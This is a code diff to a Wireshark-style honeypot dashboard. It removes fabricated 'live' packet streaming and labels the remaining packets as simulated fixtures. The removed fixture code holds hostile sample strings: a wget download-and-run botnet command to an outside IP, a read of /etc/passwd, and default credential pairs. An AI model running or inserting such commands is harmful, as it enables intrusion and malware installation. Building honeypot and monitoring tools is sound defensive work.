@@ -1,7 +1,7 @@
 /**
  * Network Packet Inspection Dashboard (Wireshark-Style Interface)
- * Streams and visualizes incoming malicious connection attempts and honeypot probes
- * with 3-pane OSI dissector tree, real hex/ASCII dump, and live Wireshark display filters.
+ * Displays explicitly generated synthetic packet fixtures. No raw socket capture
+ * backend is connected; fixtures must never be represented as live network traffic.
  */
 
 import React, { useState, useEffect, useRef, useMemo } from "react";
@@ -81,7 +81,7 @@ function stringToHex(str: string): string {
   return hex;
 }
 
-// Build complete packet mock with authentic Ethernet + IP + TCP + Payload headers
+// Build synthetic packet fixtures for the explicit UI simulation only.
 function buildMockPacket(
   packetNum: number,
   srcIp: string,
@@ -175,7 +175,7 @@ export const NetworkPacketInspector: React.FC<NetworkPacketInspectorProps> = ({
 }) => {
   const [packets, setPackets] = useState<InspectedPacket[]>([]);
   const [selectedPacketId, setSelectedPacketId] = useState<string | null>(null);
-  const [isCapturing, setIsCapturing] = useState<boolean>(true);
+  const isCapturing = false;
   const [autoScroll, setAutoScroll] = useState<boolean>(true);
   const [displayFilter, setDisplayFilter] = useState<string>("");
   const [filterService, setFilterService] = useState<string>("ALL");
@@ -192,161 +192,9 @@ export const NetworkPacketInspector: React.FC<NetworkPacketInspectorProps> = ({
   const packetListContainerRef = useRef<HTMLDivElement | null>(null);
   const packetCounterRef = useRef<number>(1);
 
-  // Seed initial packets from logs or standard background traffic
-  useEffect(() => {
-    const seed: InspectedPacket[] = [];
-    const seedSources = [
-      { ip: "185.220.101.5", port: 54102, svc: "SSH" as const, dstPort: 2222, proto: "SSHv2" as const },
-      { ip: "194.26.29.112", port: 48920, svc: "TELNET" as const, dstPort: 2323, proto: "TELNET" as const },
-      { ip: "45.154.255.88", port: 60124, svc: "WEB" as const, dstPort: 80, proto: "HTTP" as const },
-      { ip: "198.51.100.42", port: 38910, svc: "SATCOM" as const, dstPort: 2323, proto: "SATCOM" as const },
-    ];
-
-    seedSources.forEach(s => {
-      const p1 = buildMockPacket(
-        packetCounterRef.current++,
-        s.ip,
-        s.port,
-        s.dstPort,
-        "TCP",
-        "INFO",
-        "TCP_PROBE",
-        `${s.port} -> ${s.dstPort} [SYN] Seq=0 Win=64240 Len=0 MSS=1460 SACK_PERM=1`,
-        "",
-        ["SYN"],
-        "NOMINAL"
-      );
-      const p2 = buildMockPacket(
-        packetCounterRef.current++,
-        s.ip,
-        s.port,
-        s.dstPort,
-        s.proto,
-        s.svc === "SSH" ? "CRITICAL" : s.svc === "TELNET" ? "CRITICAL" : "WARN",
-        s.svc,
-        s.svc === "SSH"
-          ? "SSH-2.0-OpenSSH_8.4p1 [Client Banner] -> Auth: root:admin123"
-          : s.svc === "TELNET"
-          ? "Telnet Command Injected: 'cat /etc/passwd; uname -a'"
-          : s.svc === "WEB"
-          ? "GET /.env HTTP/1.1 [Honeytoken Alert - Trapped]"
-          : "SATCOM Carrier Intercept: Telstar 11N Transponder 42",
-        s.svc === "SSH"
-          ? "SSH-2.0-OpenSSH_8.4p1\r\nUser: root\r\nPass: admin123"
-          : s.svc === "TELNET"
-          ? "cat /etc/passwd; uname -a\r\n"
-          : s.svc === "WEB"
-          ? "GET /.env HTTP/1.1\r\nHost: 10.0.8.1\r\nUser-Agent: Mozilla/5.0\r\n\r\n"
-          : "SATCOM_FRAME_SYNC_9981::QPSK_CARRIER_UNENCRYPTED_DEMOD",
-        ["PSH", "ACK"],
-        s.svc === "SSH" || s.svc === "TELNET" ? "BLOCKED_IPTABLES" : "HONEYPOT_DECOY_CAPTURED",
-        s.svc === "SSH" ? { username: "root", password: "admin123" } : undefined,
-        s.svc === "TELNET" ? "cat /etc/passwd; uname -a" : undefined
-      );
-      seed.push(p1, p2);
-    });
-
-    setPackets(seed);
-    if (seed.length > 0) {
-      setSelectedPacketId(seed[seed.length - 1].id);
-    }
-  }, []);
-
-  // Continuous background packet streaming when capturing is active
-  useEffect(() => {
-    if (!isCapturing) return;
-
-    const interval = setInterval(() => {
-      const hostileIps = [
-        "185.220.101.45",
-        "194.26.29.88",
-        "45.154.255.102",
-        "89.248.165.77",
-        "193.142.146.33",
-        "162.247.74.200",
-      ];
-      const randomIp = hostileIps[Math.floor(Math.random() * hostileIps.length)];
-      const randomPort = Math.floor(Math.random() * 20000) + 40000;
-
-      const pick = Math.random();
-      let newPkt: InspectedPacket;
-
-      if (pick < 0.35) {
-        // SSH Probe
-        newPkt = buildMockPacket(
-          packetCounterRef.current++,
-          randomIp,
-          randomPort,
-          2222,
-          "SSHv2",
-          "CRITICAL",
-          "SSH",
-          `SSH-2.0-libssh_0.9.5 Auth Probe: 'admin' / 'password${Math.floor(Math.random() * 999)}'`,
-          `SSH-2.0-libssh_0.9.5\r\nAuth: user='admin' pass='password${Math.floor(Math.random() * 999)}'`,
-          ["PSH", "ACK"],
-          "BLOCKED_IPTABLES",
-          { username: "admin", password: `password${Math.floor(Math.random() * 999)}` }
-        );
-      } else if (pick < 0.65) {
-        // Telnet Botnet Probe
-        const cmd = Math.random() > 0.5 ? "wget http://194.26.29.88/sh; sh sh" : "cat /proc/cpuinfo; id";
-        newPkt = buildMockPacket(
-          packetCounterRef.current++,
-          randomIp,
-          randomPort,
-          2323,
-          "TELNET",
-          "CRITICAL",
-          "TELNET",
-          `Telnet Mirai Botnet Probe: '${cmd}'`,
-          `login: admin\r\npassword: admin\r\n${cmd}\r\n`,
-          ["PSH", "ACK"],
-          "BLOCKED_IPTABLES",
-          { username: "admin", password: "admin" },
-          cmd
-        );
-      } else if (pick < 0.85) {
-        // Web Honeytoken
-        const path = Math.random() > 0.5 ? "/.env" : "/wp-login.php?action=login";
-        newPkt = buildMockPacket(
-          packetCounterRef.current++,
-          randomIp,
-          randomPort,
-          80,
-          "HTTP",
-          "WARN",
-          "WEB",
-          `HTTP GET ${path} [Honeytoken Decoy Alert]`,
-          `GET ${path} HTTP/1.1\r\nHost: 10.0.8.1\r\nUser-Agent: sqlmap/1.5.2#stable\r\n\r\n`,
-          ["PSH", "ACK"],
-          "HONEYPOT_DECOY_CAPTURED"
-        );
-      } else {
-        // TCP SYN Scan
-        newPkt = buildMockPacket(
-          packetCounterRef.current++,
-          randomIp,
-          randomPort,
-          Math.random() > 0.5 ? 2222 : 2323,
-          "TCP",
-          "INFO",
-          "TCP_PROBE",
-          `${randomPort} -> 2222 [SYN] Masscan Port Sweep Probe`,
-          "",
-          ["SYN"],
-          "NOMINAL"
-        );
-      }
-
-      setPackets(prev => {
-        const next = [...prev, newPkt].slice(-300); // keep 300 packets buffer
-        return next;
-      });
-    }, 1800);
-
-    return () => clearInterval(interval);
-  }, [isCapturing]);
-
+  // There is no packet-capture provider connected. Do not seed fabricated
+  // records or generate synthetic traffic automatically. The explicit attack
+  // buttons below create simulation fixtures only.
   // Auto scroll to bottom when new packets arrive
   useEffect(() => {
     if (autoScroll && packetListContainerRef.current) {
@@ -540,18 +388,22 @@ export const NetworkPacketInspector: React.FC<NetworkPacketInspectorProps> = ({
 
   return (
     <div className="space-y-4 font-mono select-none">
+      <div className="mb-4 rounded-lg border border-amber-500/40 bg-amber-950/20 p-3 text-amber-100 text-xs font-mono">
+        SIMULATION ONLY — this view does not capture packets from a network interface. The attack-burst controls generate synthetic packet records and hex fixtures. Connected honeypot logs: {initialLogs.length}; those logs are event records, not raw packet captures.
+      </div>
       {/* 1. WIRESHARK TOP CONTROL TOOLBAR */}
       <div className="bg-[#0a0f1d] border border-blue-500/25 rounded-xl p-3.5 shadow-2xl flex flex-wrap items-center justify-between gap-3 text-xs">
         {/* Play / Pause / Clear / Burst */}
         <div className="flex flex-wrap items-center gap-2">
           <button
-            onClick={() => setIsCapturing(prev => !prev)}
+            disabled={true}
+            onClick={() => {}}
             className={`py-1.5 px-3.5 rounded-lg border font-bold flex items-center gap-1.5 transition-all cursor-pointer ${
               isCapturing
                 ? "bg-emerald-500/20 text-emerald-400 border-emerald-500/50 shadow-[0_0_12px_rgba(16,185,129,0.25)]"
                 : "bg-red-500/20 text-red-400 border-red-500/50 shadow-[0_0_12px_rgba(239,68,68,0.25)]"
             }`}
-            title={isCapturing ? "Pause Live Capture" : "Resume Live Capture"}
+            title="Live packet capture is unavailable; no capture provider is connected."
           >
             {isCapturing ? (
               <>
@@ -623,11 +475,9 @@ export const NetworkPacketInspector: React.FC<NetworkPacketInspectorProps> = ({
               Captured: <b className="text-[#14f7ff]">{packets.length} pkts</b>
             </span>
             <span className="text-slate-400">
-              Displayed: <b className="text-emerald-400">{filteredPackets.length}</b>
+              Simulated fixtures: <b className="text-emerald-400">{filteredPackets.length}</b>
             </span>
-            <span className="text-slate-400 hidden sm:inline">
-              Rate: <b className="text-amber-400">~14.2 KB/s</b>
-            </span>
+            <span className="text-slate-400 hidden sm:inline">No live capture source connected</span>
           </div>
 
           <button
